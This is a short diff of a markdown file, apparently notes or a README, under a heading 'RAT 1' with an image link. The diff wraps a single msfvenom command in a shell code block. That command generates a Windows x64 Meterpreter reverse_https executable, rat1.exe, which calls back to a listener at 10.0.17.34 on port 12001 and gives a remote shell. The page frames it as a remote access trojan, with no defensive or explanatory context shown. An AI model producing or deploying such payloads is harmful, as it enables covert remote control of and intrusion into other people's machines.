@@ -9,5 +9,9 @@
 <h3> RAT 1</h3>
 <img width="1162" height="610" alt="image" src="https://github.com/user-attachments/assets/17c60193-f6e7-41c2-a98a-aca668bd2e21" />
 
+```
+shell
 
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12001 -f exe -o rat1.exe
+
+```
